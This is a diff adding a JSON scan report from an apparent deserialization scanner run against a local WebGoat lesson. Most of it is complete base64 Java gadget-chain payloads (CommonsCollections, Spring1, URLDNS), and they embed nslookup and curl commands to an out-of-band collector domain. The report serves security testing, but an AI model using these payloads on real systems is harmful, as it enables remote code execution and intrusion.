@@ -1,0 +1,751 @@
+{
+  "target": "127.0.0.1:9104",
+  "disclaimer": "All findings are Suspected — the tool flags candidates and never auto-confirms; verify each manually.",
+  "stats": {
+    "vectors_scanned": 369,
+    "after_filter": 19,
+    "findings": 19,
+    "dynamic_strong": 1,
+    "oob": {
+      "status": "ran",
+      "collector": "http://157.245.194.153",
+      "base_domain": "oob.ethicquocthesis.id.vn",
+      "tokens_polled": 1,
+      "confirmed": 1
+    },
+    "started_at": "2026-12-10T10:31:45+07:00",
+    "finished_at": "2026-12-10T10:31:56+07:00",
+    "duration_seconds": 11.6
+  },
+  "findings": [
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/InsecureDeserialization/task",
+      "method": "POST",
+      "location": "form_body",
+      "name": "token",
+      "occurrences": 1,
+      "oob_token": "8afc6083b5b1",
+      "oob_attempts": [
+        0,
+        1,
+        2,
+        3,
+        4,
+        5,
+        6,
+        7,
+        8,
+        9,
+        10
+      ],
+      "type": "Java",
+      "subtype": null,
+      "confidence": "Medium",
+      "exploit_type": "Java Deserialization — Unknown Gadget",
+      "suggested_probe": "urldns_probe",
+      "severity": "High",
+      "severity_note": null,
+      "evidence": "dynamic-strong",
+      "notes": "Native Java serialized object (ObjectInputStream on untrusted input, CWE-502) — RCE-capable whenever any gadget library (e.g. commons-collections) is on the classpath, independent of whether a known gadget appears in this sample | Java serialized object detected but no known gadget chain found | Suggest: use URLDNS probe first to confirm deserialization | Then try common chains: CommonsCollections, Spring, Groovy",
+      "normalized": [
+        "¬í\u0000\u0005t\u0000VIf you deserialize me down, I shall become more powerful than you can possibly imagine"
+      ],
+      "mutations_count": 11,
+      "indicators": [
+        "OOB callback received (13 hit(s)) on token 8afc6083b5b1 — out-of-band interaction observed: the payload was deserialized and triggered an outbound lookup/request (suspected; verify manually — a callback does not by itself prove arbitrary code execution)",
+        "Callback came from one or more of the OOB canaries attempts[0] java_urldns (URLDNS), attempts[1] java_rce_escalation (CommonsCollections6), attempts[2] java_rce_escalation (CommonsCollections6), attempts[3] java_rce_escalation (CommonsCollections1), attempts[4] java_rce_escalation (CommonsCollections1), attempts[5] java_rce_escalation (Spring1), attempts[6] java_rce_escalation (Spring1), attempts[7] java_rce_escalation (CommonsBeanutils1), attempts[8] java_rce_escalation (CommonsBeanutils1), attempts[9] java_rce_escalation (CommonsCollections4), attempts[10] java_rce_escalation (CommonsCollections4) — they share this vector's token, so the collector cannot tell which one fired",
+        "Observation: response length changed by +44 bytes (baseline=311 mutated=355, same status 200) — possible behavioral change, verify manually",
+        "Response content differs in a small, localized way despite same status (similarity=0.83) (baseline='{\\n  \"assignment\" : \"InsecureDeserializationTask\",\\n  \"attemptWasMade\" : true,\\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let\\'s try again with the r' mutated='{\\n  \"assignment\" : \"InsecureDeserializationTask\",\\n  \"attemptWasMade\" : true,\\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. Good try! because the code is not checking this after running ')"
+      ],
+      "attempts": [
+        {
+          "payload_type": "java_urldns",
+          "chain": "URLDNS",
+          "command": "http://8afc6083b5b1.oob.ethicquocthesis.id.vn",
+          "function": null,
+          "payload": "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhwP0AAAAAAAAx3CAAAABAAAAABc3IADGphdmEubmV0LlVSTJYlNzYa/ORyAwAHSQAIaGFzaENvZGVJAARwb3J0TAAJYXV0aG9yaXR5dAASTGphdmEvbGFuZy9TdHJpbmc7TAAEZmlsZXEAfgADTAAEaG9zdHEAfgADTAAIcHJvdG9jb2xxAH4AA0wAA3JlZnEAfgADeHD//////////3QAJjhhZmM2MDgzYjViMS5vb2IuZXRoaWNxdW9jdGhlc2lzLmlkLnZudAAAcQB+AAV0AARodHRwcHh0AC1odHRwOi8vOGFmYzYwODNiNWIxLm9vYi5ldGhpY3F1b2N0aGVzaXMuaWQudm54",
+          "oob_canary": true,
+          "oob_kind": "lookup",
+          "signal": "strong",
+          "indicators": [
+            "Observation: response length changed by +44 bytes (baseline=311 mutated=355, same status 200) — possible behavioral change, verify manually",
+            "Response content differs in a small, localized way despite same status (similarity=0.83) (baseline='{\\n  \"assignment\" : \"InsecureDeserializationTask\",\\n  \"attemptWasMade\" : true,\\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let\\'s try again with the r' mutated='{\\n  \"assignment\" : \"InsecureDeserializationTask\",\\n  \"attemptWasMade\" : true,\\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. Good try! because the code is not checking this after running ')"
+          ],
+          "baseline": {
+            "status": 200,
+            "length": 311,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let's try again with the right object.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          },
+          "mutated": {
+            "status": 200,
+            "length": 355,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. Good try! because the code is not checking this after running the readObject(). Let's try again with the right object.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          }
+        },
+        {
+          "payload_type": "java_rce_escalation",
+          "chain": "CommonsCollections6",
+          "command": "nslookup 8afc6083b5b1.oob.ethicquocthesis.id.vn",
+          "function": null,
+          "payload": "rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZWWuLc0AwAAeHB3DAAAAAI/QAAAAAAAAXNyADRvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMua2V5dmFsdWUuVGllZE1hcEVudHJ5iq3SmznBH9sCAAJMAANrZXl0ABJMamF2YS9sYW5nL09iamVjdDtMAANtYXB0AA9MamF2YS91dGlsL01hcDt4cHQAA2Zvb3NyACpvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMubWFwLkxhenlNYXBu5ZSCnnkQlAMAAUwAB2ZhY3Rvcnl0ACxMb3JnL2FwYWNoZS9jb21tb25zL2NvbGxlY3Rpb25zL1RyYW5zZm9ybWVyO3hwc3IAOm9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5mdW5jdG9ycy5DaGFpbmVkVHJhbnNmb3JtZXIwx5fsKHqXBAIAAVsADWlUcmFuc2Zvcm1lcnN0AC1bTG9yZy9hcGFjaGUvY29tbW9ucy9jb2xsZWN0aW9ucy9UcmFuc2Zvcm1lcjt4cHVyAC1bTG9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5UcmFuc2Zvcm1lcju9Virx2DQYmQIAAHhwAAAABXNyADtvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuQ29uc3RhbnRUcmFuc2Zvcm1lclh2kBFBArGUAgABTAAJaUNvbnN0YW50cQB+AAN4cHZyABFqYXZhLmxhbmcuUnVudGltZQAAAAAAAAAAAAAAeHBzcgA6b3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zLmZ1bmN0b3JzLkludm9rZXJUcmFuc2Zvcm1lcofo/2t7fM44AgADWwAFaUFyZ3N0ABNbTGphdmEvbGFuZy9PYmplY3Q7TAALaU1ldGhvZE5hbWV0ABJMamF2YS9sYW5nL1N0cmluZztbAAtpUGFyYW1UeXBlc3QAEltMamF2YS9sYW5nL0NsYXNzO3hwdXIAE1tMamF2YS5sYW5nLk9iamVjdDuQzlifEHMpbAIAAHhwAAAAAnQACmdldFJ1bnRpbWV1cgASW0xqYXZhLmxhbmcuQ2xhc3M7qxbXrsvNWpkCAAB4cAAAAAB0AAlnZXRNZXRob2R1cQB+ABsAAAACdnIAEGphdmEubGFuZy5TdHJpbmeg8KQ4ejuzQgIAAHhwdnEAfgAbc3EAfgATdXEAfgAYAAAAAnB1cQB+ABgAAAAAdAAGaW52b2tldXEAfgAbAAAAAnZyABBqYXZhLmxhbmcuT2JqZWN0AAAAAAAAAAAAAAB4cHZxAH4AGHNxAH4AE3VyABNbTGphdmEubGFuZy5TdHJpbmc7rdJW5+kde0cCAAB4cAAAAAF0AC9uc2xvb2t1cCA4YWZjNjA4M2I1YjEub29iLmV0aGljcXVvY3RoZXNpcy5pZC52bnQABGV4ZWN1cQB+ABsAAAABcQB+ACBzcQB+AA9zcgARamF2YS5sYW5nLkludGVnZXIS4qCk94GHOAIAAUkABXZhbHVleHIAEGphdmEubGFuZy5OdW1iZXKGrJUdC5TgiwIAAHhwAAAAAXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhwP0AAAAAAAAB3CAAAABAAAAAAeHh4",
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "signal": "weak",
+          "indicators": [
+            "Observation: response length changed by -27 bytes (baseline=311 mutated=284, same status 200) — possible behavioral change, verify manually"
+          ],
+          "baseline": {
+            "status": 200,
+            "length": 311,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let's try again with the right object.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          },
+          "mutated": {
+            "status": 200,
+            "length": 284,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"The serialization id does not match. Probably the version has been updated. Let's try again.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          }
+        },
+        {
+          "payload_type": "java_rce_escalation",
+          "chain": "CommonsCollections6",
+          "command": "curl http://8afc6083b5b1.oob.ethicquocthesis.id.vn/cc-rce-confirmed",
+          "function": null,
+          "payload": "rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZWWuLc0AwAAeHB3DAAAAAI/QAAAAAAAAXNyADRvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMua2V5dmFsdWUuVGllZE1hcEVudHJ5iq3SmznBH9sCAAJMAANrZXl0ABJMamF2YS9sYW5nL09iamVjdDtMAANtYXB0AA9MamF2YS91dGlsL01hcDt4cHQAA2Zvb3NyACpvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMubWFwLkxhenlNYXBu5ZSCnnkQlAMAAUwAB2ZhY3Rvcnl0ACxMb3JnL2FwYWNoZS9jb21tb25zL2NvbGxlY3Rpb25zL1RyYW5zZm9ybWVyO3hwc3IAOm9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5mdW5jdG9ycy5DaGFpbmVkVHJhbnNmb3JtZXIwx5fsKHqXBAIAAVsADWlUcmFuc2Zvcm1lcnN0AC1bTG9yZy9hcGFjaGUvY29tbW9ucy9jb2xsZWN0aW9ucy9UcmFuc2Zvcm1lcjt4cHVyAC1bTG9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5UcmFuc2Zvcm1lcju9Virx2DQYmQIAAHhwAAAABXNyADtvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuQ29uc3RhbnRUcmFuc2Zvcm1lclh2kBFBArGUAgABTAAJaUNvbnN0YW50cQB+AAN4cHZyABFqYXZhLmxhbmcuUnVudGltZQAAAAAAAAAAAAAAeHBzcgA6b3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zLmZ1bmN0b3JzLkludm9rZXJUcmFuc2Zvcm1lcofo/2t7fM44AgADWwAFaUFyZ3N0ABNbTGphdmEvbGFuZy9PYmplY3Q7TAALaU1ldGhvZE5hbWV0ABJMamF2YS9sYW5nL1N0cmluZztbAAtpUGFyYW1UeXBlc3QAEltMamF2YS9sYW5nL0NsYXNzO3hwdXIAE1tMamF2YS5sYW5nLk9iamVjdDuQzlifEHMpbAIAAHhwAAAAAnQACmdldFJ1bnRpbWV1cgASW0xqYXZhLmxhbmcuQ2xhc3M7qxbXrsvNWpkCAAB4cAAAAAB0AAlnZXRNZXRob2R1cQB+ABsAAAACdnIAEGphdmEubGFuZy5TdHJpbmeg8KQ4ejuzQgIAAHhwdnEAfgAbc3EAfgATdXEAfgAYAAAAAnB1cQB+ABgAAAAAdAAGaW52b2tldXEAfgAbAAAAAnZyABBqYXZhLmxhbmcuT2JqZWN0AAAAAAAAAAAAAAB4cHZxAH4AGHNxAH4AE3VyABNbTGphdmEubGFuZy5TdHJpbmc7rdJW5+kde0cCAAB4cAAAAAF0AENjdXJsIGh0dHA6Ly84YWZjNjA4M2I1YjEub29iLmV0aGljcXVvY3RoZXNpcy5pZC52bi9jYy1yY2UtY29uZmlybWVkdAAEZXhlY3VxAH4AGwAAAAFxAH4AIHNxAH4AD3NyABFqYXZhLmxhbmcuSW50ZWdlchLioKT3gYc4AgABSQAFdmFsdWV4cgAQamF2YS5sYW5nLk51bWJlcoaslR0LlOCLAgAAeHAAAAABc3IAEWphdmEudXRpbC5IYXNoTWFwBQfawcMWYNEDAAJGAApsb2FkRmFjdG9ySQAJdGhyZXNob2xkeHA/QAAAAAAAAHcIAAAAEAAAAAB4eHg=",
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "signal": "weak",
+          "indicators": [
+            "Observation: response length changed by -27 bytes (baseline=311 mutated=284, same status 200) — possible behavioral change, verify manually"
+          ],
+          "baseline": {
+            "status": 200,
+            "length": 311,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let's try again with the right object.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          },
+          "mutated": {
+            "status": 200,
+            "length": 284,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"The serialization id does not match. Probably the version has been updated. Let's try again.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          }
+        },
+        {
+          "payload_type": "java_rce_escalation",
+          "chain": "CommonsCollections1",
+          "command": "nslookup 8afc6083b5b1.oob.ethicquocthesis.id.vn",
+          "function": null,
+          "payload": "rO0ABXNyADJzdW4ucmVmbGVjdC5hbm5vdGF0aW9uLkFubm90YXRpb25JbnZvY2F0aW9uSGFuZGxlclXK9Q8Vy36lAgACTAAMbWVtYmVyVmFsdWVzdAAPTGphdmEvdXRpbC9NYXA7TAAEdHlwZXQAEUxqYXZhL2xhbmcvQ2xhc3M7eHBzfQAAAAEADWphdmEudXRpbC5NYXB4cgAXamF2YS5sYW5nLnJlZmxlY3QuUHJveHnhJ9ogzBBDywIAAUwAAWh0ACVMamF2YS9sYW5nL3JlZmxlY3QvSW52b2NhdGlvbkhhbmRsZXI7eHBzcQB+AABzcgAqb3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zLm1hcC5MYXp5TWFwbuWUgp55EJQDAAFMAAdmYWN0b3J5dAAsTG9yZy9hcGFjaGUvY29tbW9ucy9jb2xsZWN0aW9ucy9UcmFuc2Zvcm1lcjt4cHNyADpvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuQ2hhaW5lZFRyYW5zZm9ybWVyMMeX7Ch6lwQCAAFbAA1pVHJhbnNmb3JtZXJzdAAtW0xvcmcvYXBhY2hlL2NvbW1vbnMvY29sbGVjdGlvbnMvVHJhbnNmb3JtZXI7eHB1cgAtW0xvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuVHJhbnNmb3JtZXI7vVYq8dg0GJkCAAB4cAAAAAVzcgA7b3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zLmZ1bmN0b3JzLkNvbnN0YW50VHJhbnNmb3JtZXJYdpARQQKxlAIAAUwACWlDb25zdGFudHQAEkxqYXZhL2xhbmcvT2JqZWN0O3hwdnIAEWphdmEubGFuZy5SdW50aW1lAAAAAAAAAAAAAAB4cHNyADpvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuSW52b2tlclRyYW5zZm9ybWVyh+j/a3t8zjgCAANbAAVpQXJnc3QAE1tMamF2YS9sYW5nL09iamVjdDtMAAtpTWV0aG9kTmFtZXQAEkxqYXZhL2xhbmcvU3RyaW5nO1sAC2lQYXJhbVR5cGVzdAASW0xqYXZhL2xhbmcvQ2xhc3M7eHB1cgATW0xqYXZhLmxhbmcuT2JqZWN0O5DOWJ8QcylsAgAAeHAAAAACdAAKZ2V0UnVudGltZXVyABJbTGphdmEubGFuZy5DbGFzczurFteuy81amQIAAHhwAAAAAHQACWdldE1ldGhvZHVxAH4AHgAAAAJ2cgAQamF2YS5sYW5nLlN0cmluZ6DwpDh6O7NCAgAAeHB2cQB+AB5zcQB+ABZ1cQB+ABsAAAACcHVxAH4AGwAAAAB0AAZpbnZva2V1cQB+AB4AAAACdnIAEGphdmEubGFuZy5PYmplY3QAAAAAAAAAAAAAAHhwdnEAfgAbc3EAfgAWdXIAE1tMamF2YS5sYW5nLlN0cmluZzut0lbn6R17RwIAAHhwAAAAAXQAL25zbG9va3VwIDhhZmM2MDgzYjViMS5vb2IuZXRoaWNxdW9jdGhlc2lzLmlkLnZudAAEZXhlY3VxAH4AHgAAAAFxAH4AI3NxAH4AEXNyABFqYXZhLmxhbmcuSW50ZWdlchLioKT3gYc4AgABSQAFdmFsdWV4cgAQamF2YS5sYW5nLk51bWJlcoaslR0LlOCLAgAAeHAAAAABc3IAEWphdmEudXRpbC5IYXNoTWFwBQfawcMWYNEDAAJGAApsb2FkRmFjdG9ySQAJdGhyZXNob2xkeHA/QAAAAAAAAHcIAAAAEAAAAAB4eHZyABJqYXZhLmxhbmcuT3ZlcnJpZGUAAAAAAAAAAAAAAHhwcQB+ADo=",
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "signal": "weak",
+          "indicators": [
+            "Observation: response length changed by -27 bytes (baseline=311 mutated=284, same status 200) — possible behavioral change, verify manually"
+          ],
+          "baseline": {
+            "status": 200,
+            "length": 311,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let's try again with the right object.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          },
+          "mutated": {
+            "status": 200,
+            "length": 284,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"The serialization id does not match. Probably the version has been updated. Let's try again.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          }
+        },
+        {
+          "payload_type": "java_rce_escalation",
+          "chain": "CommonsCollections1",
+          "command": "curl http://8afc6083b5b1.oob.ethicquocthesis.id.vn/cc-rce-confirmed",
+          "function": null,
+          "payload": "rO0ABXNyADJzdW4ucmVmbGVjdC5hbm5vdGF0aW9uLkFubm90YXRpb25JbnZvY2F0aW9uSGFuZGxlclXK9Q8Vy36lAgACTAAMbWVtYmVyVmFsdWVzdAAPTGphdmEvdXRpbC9NYXA7TAAEdHlwZXQAEUxqYXZhL2xhbmcvQ2xhc3M7eHBzfQAAAAEADWphdmEudXRpbC5NYXB4cgAXamF2YS5sYW5nLnJlZmxlY3QuUHJveHnhJ9ogzBBDywIAAUwAAWh0ACVMamF2YS9sYW5nL3JlZmxlY3QvSW52b2NhdGlvbkhhbmRsZXI7eHBzcQB+AABzcgAqb3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zLm1hcC5MYXp5TWFwbuWUgp55EJQDAAFMAAdmYWN0b3J5dAAsTG9yZy9hcGFjaGUvY29tbW9ucy9jb2xsZWN0aW9ucy9UcmFuc2Zvcm1lcjt4cHNyADpvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuQ2hhaW5lZFRyYW5zZm9ybWVyMMeX7Ch6lwQCAAFbAA1pVHJhbnNmb3JtZXJzdAAtW0xvcmcvYXBhY2hlL2NvbW1vbnMvY29sbGVjdGlvbnMvVHJhbnNmb3JtZXI7eHB1cgAtW0xvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuVHJhbnNmb3JtZXI7vVYq8dg0GJkCAAB4cAAAAAVzcgA7b3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zLmZ1bmN0b3JzLkNvbnN0YW50VHJhbnNmb3JtZXJYdpARQQKxlAIAAUwACWlDb25zdGFudHQAEkxqYXZhL2xhbmcvT2JqZWN0O3hwdnIAEWphdmEubGFuZy5SdW50aW1lAAAAAAAAAAAAAAB4cHNyADpvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuSW52b2tlclRyYW5zZm9ybWVyh+j/a3t8zjgCAANbAAVpQXJnc3QAE1tMamF2YS9sYW5nL09iamVjdDtMAAtpTWV0aG9kTmFtZXQAEkxqYXZhL2xhbmcvU3RyaW5nO1sAC2lQYXJhbVR5cGVzdAASW0xqYXZhL2xhbmcvQ2xhc3M7eHB1cgATW0xqYXZhLmxhbmcuT2JqZWN0O5DOWJ8QcylsAgAAeHAAAAACdAAKZ2V0UnVudGltZXVyABJbTGphdmEubGFuZy5DbGFzczurFteuy81amQIAAHhwAAAAAHQACWdldE1ldGhvZHVxAH4AHgAAAAJ2cgAQamF2YS5sYW5nLlN0cmluZ6DwpDh6O7NCAgAAeHB2cQB+AB5zcQB+ABZ1cQB+ABsAAAACcHVxAH4AGwAAAAB0AAZpbnZva2V1cQB+AB4AAAACdnIAEGphdmEubGFuZy5PYmplY3QAAAAAAAAAAAAAAHhwdnEAfgAbc3EAfgAWdXIAE1tMamF2YS5sYW5nLlN0cmluZzut0lbn6R17RwIAAHhwAAAAAXQAQ2N1cmwgaHR0cDovLzhhZmM2MDgzYjViMS5vb2IuZXRoaWNxdW9jdGhlc2lzLmlkLnZuL2NjLXJjZS1jb25maXJtZWR0AARleGVjdXEAfgAeAAAAAXEAfgAjc3EAfgARc3IAEWphdmEubGFuZy5JbnRlZ2VyEuKgpPeBhzgCAAFJAAV2YWx1ZXhyABBqYXZhLmxhbmcuTnVtYmVyhqyVHQuU4IsCAAB4cAAAAAFzcgARamF2YS51dGlsLkhhc2hNYXAFB9rBwxZg0QMAAkYACmxvYWRGYWN0b3JJAAl0aHJlc2hvbGR4cD9AAAAAAAAAdwgAAAAQAAAAAHh4dnIAEmphdmEubGFuZy5PdmVycmlkZQAAAAAAAAAAAAAAeHBxAH4AOg==",
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "signal": "weak",
+          "indicators": [
+            "Observation: response length changed by -27 bytes (baseline=311 mutated=284, same status 200) — possible behavioral change, verify manually"
+          ],
+          "baseline": {
+            "status": 200,
+            "length": 311,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let's try again with the right object.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          },
+          "mutated": {
+            "status": 200,
+            "length": 284,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"The serialization id does not match. Probably the version has been updated. Let's try again.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          }
+        },
+        {
+          "payload_type": "java_rce_escalation",
+          "chain": "Spring1",
+          "command": "nslookup 8afc6083b5b1.oob.ethicquocthesis.id.vn",
+          "function": null,
+          "payload": "rO0ABXNyAElvcmcuc3ByaW5nZnJhbWV3b3JrLmNvcmUuU2VyaWFsaXphYmxlVHlwZVdyYXBwZXIkTWV0aG9kSW52b2tlVHlwZVByb3ZpZGVyskq0B4tBGtcCAANJAAVpbmRleEwACm1ldGhvZE5hbWV0ABJMamF2YS9sYW5nL1N0cmluZztMAAhwcm92aWRlcnQAP0xvcmcvc3ByaW5nZnJhbWV3b3JrL2NvcmUvU2VyaWFsaXphYmxlVHlwZVdyYXBwZXIkVHlwZVByb3ZpZGVyO3hwAAAAAHQADm5ld1RyYW5zZm9ybWVyc30AAAABAD1vcmcuc3ByaW5nZnJhbWV3b3JrLmNvcmUuU2VyaWFsaXphYmxlVHlwZVdyYXBwZXIkVHlwZVByb3ZpZGVyeHIAF2phdmEubGFuZy5yZWZsZWN0LlByb3h54SfaIMwQQ8sCAAFMAAFodAAlTGphdmEvbGFuZy9yZWZsZWN0L0ludm9jYXRpb25IYW5kbGVyO3hwc3IAMnN1bi5yZWZsZWN0LmFubm90YXRpb24uQW5ub3RhdGlvbkludm9jYXRpb25IYW5kbGVyVcr1DxXLfqUCAAJMAAxtZW1iZXJWYWx1ZXN0AA9MamF2YS91dGlsL01hcDtMAAR0eXBldAARTGphdmEvbGFuZy9DbGFzczt4cHNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhwP0AAAAAAAAx3CAAAABAAAAABdAAHZ2V0VHlwZXN9AAAAAgAWamF2YS5sYW5nLnJlZmxlY3QuVHlwZQAdamF2YXgueG1sLnRyYW5zZm9ybS5UZW1wbGF0ZXN4cQB+AAZzcgBgb3JnLnNwcmluZ2ZyYW1ld29yay5iZWFucy5mYWN0b3J5LnN1cHBvcnQuQXV0b3dpcmVVdGlscyRPYmplY3RGYWN0b3J5RGVsZWdhdGluZ0ludm9jYXRpb25IYW5kbGVyhWLLwAz9MRMCAAFMAA1vYmplY3RGYWN0b3J5dAAxTG9yZy9zcHJpbmdmcmFtZXdvcmsvYmVhbnMvZmFjdG9yeS9PYmplY3RGYWN0b3J5O3hwc30AAAABAC9vcmcuc3ByaW5nZnJhbWV3b3JrLmJlYW5zLmZhY3RvcnkuT2JqZWN0RmFjdG9yeXhxAH4ABnNxAH4ACXNxAH4ADT9AAAAAAAAMdwgAAAAQAAAAAXQACWdldE9iamVjdHNyADpjb20uc3VuLm9yZy5hcGFjaGUueGFsYW4uaW50ZXJuYWwueHNsdGMudHJheC5UZW1wbGF0ZXNJbXBsCVdPwW6sqzMDAAZJAA1faW5kZW50TnVtYmVySQAOX3RyYW5zbGV0SW5kZXhbAApfYnl0ZWNvZGVzdAADW1tCWwAGX2NsYXNzdAASW0xqYXZhL2xhbmcvQ2xhc3M7TAAFX25hbWVxAH4AAUwAEV9vdXRwdXRQcm9wZXJ0aWVzdAAWTGphdmEvdXRpbC9Qcm9wZXJ0aWVzO3hwAAAAAP////91cgADW1tCS/0ZFWdn2zcCAAB4cAAAAAJ1cgACW0Ks8xf4BghU4AIAAHhwAAAGwcr+ur4AAAAyADkKAAMAIgcANwcAJQcAJgEAEHNlcmlhbFZlcnNpb25VSUQBAAFKAQANQ29uc3RhbnRWYWx1ZQWtIJPzkd3vPgEABjxpbml0PgEAAygpVgEABENvZGUBAA9MaW5lTnVtYmVyVGFibGUBABJMb2NhbFZhcmlhYmxlVGFibGUBAAR0aGlzAQATU3R1YlRyYW5zbGV0UGF5bG9hZAEADElubmVyQ2xhc3NlcwEANUx5c29zZXJpYWwvcGF5bG9hZHMvdXRpbC9HYWRnZXRzJFN0dWJUcmFuc2xldFBheWxvYWQ7AQAJdHJhbnNmb3JtAQByKExjb20vc3VuL29yZy9hcGFjaGUveGFsYW4vaW50ZXJuYWwveHNsdGMvRE9NO1tMY29tL3N1bi9vcmcvYXBhY2hlL3htbC9pbnRlcm5hbC9zZXJpYWxpemVyL1NlcmlhbGl6YXRpb25IYW5kbGVyOylWAQAIZG9jdW1lbnQBAC1MY29tL3N1bi9vcmcvYXBhY2hlL3hhbGFuL2ludGVybmFsL3hzbHRjL0RPTTsBAAhoYW5kbGVycwEAQltMY29tL3N1bi9vcmcvYXBhY2hlL3htbC9pbnRlcm5hbC9zZXJpYWxpemVyL1NlcmlhbGl6YXRpb25IYW5kbGVyOwEACkV4Y2VwdGlvbnMHACcBAKYoTGNvbS9zdW4vb3JnL2FwYWNoZS94YWxhbi9pbnRlcm5hbC94c2x0Yy9ET007TGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvZHRtL0RUTUF4aXNJdGVyYXRvcjtMY29tL3N1bi9vcmcvYXBhY2hlL3htbC9pbnRlcm5hbC9zZXJpYWxpemVyL1NlcmlhbGl6YXRpb25IYW5kbGVyOylWAQAIaXRlcmF0b3IBADVMY29tL3N1bi9vcmcvYXBhY2hlL3htbC9pbnRlcm5hbC9kdG0vRFRNQXhpc0l0ZXJhdG9yOwEAB2hhbmRsZXIBAEFMY29tL3N1bi9vcmcvYXBhY2hlL3htbC9pbnRlcm5hbC9zZXJpYWxpemVyL1NlcmlhbGl6YXRpb25IYW5kbGVyOwEAClNvdXJjZUZpbGUBAAxHY